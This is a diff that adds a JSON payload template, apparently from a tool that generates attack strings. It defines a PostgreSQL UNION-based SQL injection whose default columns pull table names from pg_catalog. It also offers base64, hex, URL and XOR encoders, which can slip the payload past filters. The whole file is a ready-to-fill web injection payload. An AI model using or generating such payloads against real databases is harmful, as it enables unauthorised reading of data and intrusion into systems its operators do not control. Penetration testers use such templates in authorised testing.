@@ -1,0 +1,46 @@
+{
+  "id": "sqli.postgres.union",
+  "category": "sqli",
+  "name": "PostgreSQL UNION-based injection",
+  "description": "UNION ALL SELECT; Postgres uses || concat and -- comment.",
+  "fields": [
+    {
+      "name": "columns",
+      "type": "string",
+      "label": "SELECT columns",
+      "default": "1,2,(SELECT string_agg(tablename,',') FROM pg_catalog.pg_tables)",
+      "description": "Comma-separated columns/expressions to select"
+    },
+    {
+      "name": "table",
+      "type": "string",
+      "label": "FROM table",
+      "default": "pg_catalog.pg_class",
+      "description": "Target table/view"
+    },
+    {
+      "name": "where",
+      "type": "string",
+      "label": "WHERE clause",
+      "default": "",
+      "description": "Optional filter (include the WHERE keyword)",
+      "required": false
+    }
+  ],
+  "template": "' UNION ALL SELECT {{columns}} FROM {{table}} {{where}}-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
